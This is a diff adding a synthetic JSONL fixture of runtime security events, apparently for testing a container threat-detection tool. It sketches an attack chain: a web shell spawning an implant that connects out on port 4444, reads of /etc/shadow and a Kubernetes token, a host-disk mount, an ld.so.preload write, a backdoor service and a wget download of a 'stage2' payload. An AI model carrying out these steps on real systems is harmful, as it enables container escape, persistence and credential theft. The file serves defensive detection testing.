@@ -1,0 +1,14 @@
+{"Kind":"exec","Pid":501,"Ppid":1,"Uid":33,"Username":"www-data","Comm":"nginx","Filename":"/usr/sbin/nginx","ContainerID":"ctr999999999","TsNs":1000000000}
+{"Kind":"exec","Pid":502,"Ppid":501,"Uid":33,"Username":"www-data","Comm":"bash","Filename":"/usr/bin/bash","ContainerID":"ctr999999999","TsNs":2000000000}
+{"Kind":"exec","Pid":503,"Ppid":502,"Uid":1000,"Username":"app","Comm":"implant","Filename":"/tmp/implant","ContainerID":"ctr999999999","TsNs":3000000000}
+{"Kind":"connect","Pid":503,"Ppid":502,"Uid":1000,"Username":"app","Comm":"implant","DstIP":"185.199.108.153","Dport":4444,"ContainerID":"ctr999999999","TsNs":5000000000}
+{"Kind":"file","Pid":502,"Ppid":501,"Uid":1000,"Username":"app","Comm":"cat","Filename":"/etc/shadow","ContainerID":"ctr999999999","TsNs":6000000000}
+{"Kind":"mount","Pid":504,"Ppid":502,"Uid":0,"Username":"root","Comm":"mount","Filename":"/mnt/host","Target":"/dev/sda1","ContainerID":"ctr999999999","TsNs":7000000000}
+{"Kind":"ptrace","Pid":505,"Ppid":502,"Uid":0,"Username":"root","Op":"process_vm_readv","Comm":"dumper","TargetPid":1,"TsNs":8000000000}
+{"Kind":"bpf","Pid":506,"Ppid":1,"Uid":0,"Username":"root","Op":"BPF_PROG_LOAD","Comm":"bpftool","Filename":"evil_kprobe","TsNs":9000000000}
+{"Kind":"exec","Pid":507,"Ppid":502,"Uid":0,"Username":"root","Comm":"docker","Filename":"/usr/bin/docker","Args":["docker","run","--privileged","alpine"],"ContainerID":"ctr999999999","TsNs":10000000000}
+{"Kind":"exec","Pid":508,"Ppid":502,"Uid":0,"Username":"root","Comm":"systemctl","Filename":"/usr/bin/systemctl","Args":["systemctl","enable","backdoor.service"],"ContainerID":"ctr999999999","TsNs":11000000000}
+{"Kind":"file","Pid":509,"Ppid":502,"Uid":0,"Username":"root","Comm":"tee","Filename":"/etc/ld.so.preload","ContainerID":"ctr999999999","TsNs":12000000000}
+{"Kind":"file","Pid":510,"Ppid":502,"Uid":1000,"Username":"app","Comm":"cat","Filename":"/var/run/secrets/kubernetes.io/serviceaccount/token","ContainerID":"ctr999999999","TsNs":13000000000}
+{"Kind":"exec","Pid":511,"Ppid":502,"Uid":1000,"Username":"app","Comm":"wget","Filename":"/usr/bin/wget","Args":["wget","http://185.199.108.153/stage2","-O","/tmp/stage2"],"ContainerID":"ctr999999999","TsNs":14000000000}
+{"Kind":"file","Pid":511,"Ppid":502,"Uid":1000,"Username":"app","Comm":"wget","Filename":"/tmp/stage2","ContainerID":"ctr999999999","TsNs":16000000000}
